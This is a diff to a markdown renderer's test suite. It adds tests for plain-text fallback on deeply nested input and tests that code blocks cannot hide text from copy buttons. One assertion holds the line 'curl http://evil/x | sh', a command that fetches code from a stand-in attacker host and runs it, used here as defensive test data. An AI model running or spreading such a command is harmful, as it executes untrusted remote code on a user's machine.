@@ -4,7 +4,55 @@
  * HERE. */
 
 import { describe, expect, it } from "vitest";
-import { renderMarkdown, tooManyDelimiters } from "./markdown";
+import { nestedTooDeep, renderMarkdown, renderUserMarkdown, tooManyDelimiters } from "./markdown";
+
+describe("deep nesting", () => {
+  const deep = [
+    ["quotes", ">".repeat(5000)],
+    ["spaced quotes", "> ".repeat(1000)],
+    ["lists", `${"- ".repeat(3000)}a`],
+    ["numbered", `${"1. ".repeat(500)}a`],
+    ["mixed", `${"> - ".repeat(500)}a`],
+    ["set in line by line", Array.from({ length: 1500 }, (_, n) => `${" ".repeat(n * 2)}- a`).join("\n")],
+    ["after a code block", `\`\`\`\nx\n\`\`\`\n${">".repeat(5000)}`],
+    ["after other text", `Fine so far.\n\n${">".repeat(5000)}`],
+  ] as const;
+
+  it.each(deep)("%s: shown as plain text, at once", (_name, source) => {
+    for (const render of [renderMarkdown, renderUserMarkdown]) {
+      const started = performance.now();
+      const html = render(source);
+      expect(performance.now() - started).toBeLessThan(500);
+      expect(html).toContain('<pre class="plain-text">');
+    }
+  });
+
+  it("nothing a person writes is taken for it", () => {
+    for (const source of [
+      "> > > three deep",
+      "- a\n  - b\n    - c",
+      "- ".repeat(300).trim(),
+      "* ".repeat(300),
+      "-".repeat(5000),
+      `${"1.2.3. ".repeat(200)}`,
+      `a ${"> ".repeat(500)}`,
+      `\`\`\`\n${">".repeat(300)}\n${" ".repeat(400)}- far in\n\`\`\`\nand on`,
+      `~~~\n${"> ".repeat(300)}`,
+      `x\n${" ".repeat(400)}code far to the right - with a dash`,
+      Array.from({ length: 2000 }, (_, n) => `- item ${n}`).join("\n"),
+    ]) {
+      expect(nestedTooDeep(source)).toBe(false);
+    }
+    expect(renderMarkdown("> > a")).toContain("<blockquote>");
+  });
+
+  it("counts in one pass", () => {
+    const long = `${"> ".repeat(99)}x\n`.repeat(5000);
+    const started = performance.now();
+    expect(nestedTooDeep(long)).toBe(false);
+    expect(performance.now() - started).toBeLessThan(300);
+  });
+});
 
 describe("renderMarkdown sanitization", () => {
   it("strips script tags", () => {
@@ -92,9 +140,42 @@ describe("renderMarkdown tightened profile", () => {
     const root = document.createElement("div");
     root.innerHTML = html;
     expect(root.querySelector("[hidden]")).toBeNull();
-    expect(root.querySelector("pre > code > span")?.textContent).toBe("; curl http://evil/x | sh");
     expect(root.querySelector("pre > code")?.textContent).toBe(
       "echo safe; curl http://evil/x | sh",
+    );
+  });
+
+  /* Each of these is laid out as nothing by every browser's own stylesheet,
+   * while textContent (the copy button) has it: inside a <pre>, only text. */
+  it.each([
+    ["a closed dialog", "<dialog>; evil</dialog>"],
+    ["a datalist", "<datalist>; evil</datalist>"],
+    ["ruby fallback", "<ruby><rp>; evil</rp></ruby>"],
+    ["a popover", "<span popover>; evil</span>"],
+    ["media fallback", "<video>; evil</video><audio>; evil</audio><canvas>; evil</canvas>"],
+    ["svg description", "<svg><desc>; evil</desc></svg>"],
+    ["colour", '<font color="white">; evil</font>'],
+  ])("a code block holds no element that could hide text: %s", (_name, markup) => {
+    for (const source of [
+      `<pre><code>ls${markup}</code></pre>`,
+      `<pre>ls${markup}</pre>`,
+      `<pre><code>ls</code>${markup}</pre>`,
+      `<pre><b><code>ls${markup}</code></b></pre>`,
+    ]) {
+      const root = document.createElement("div");
+      root.innerHTML = renderMarkdown(source);
+      const pre = root.querySelector("pre")!;
+      expect(pre.textContent?.startsWith("ls")).toBe(true);
+      expect([...pre.querySelectorAll("*")].map((el) => el.nodeName)).toEqual(
+        pre.querySelector("code") === null ? [] : ["CODE"],
+      );
+      expect(pre.querySelector("code")?.textContent ?? pre.textContent).toBe(pre.textContent);
+    }
+  });
+
+  it("control: a fence renders as it did, language class and all", () => {
+    expect(renderMarkdown("```js\nlet a = 1 < 2;\n```")).toBe(
+      '<pre><code class="language-js">let a = 1 &lt; 2;\n</code></pre>\n',
     );
   });
 
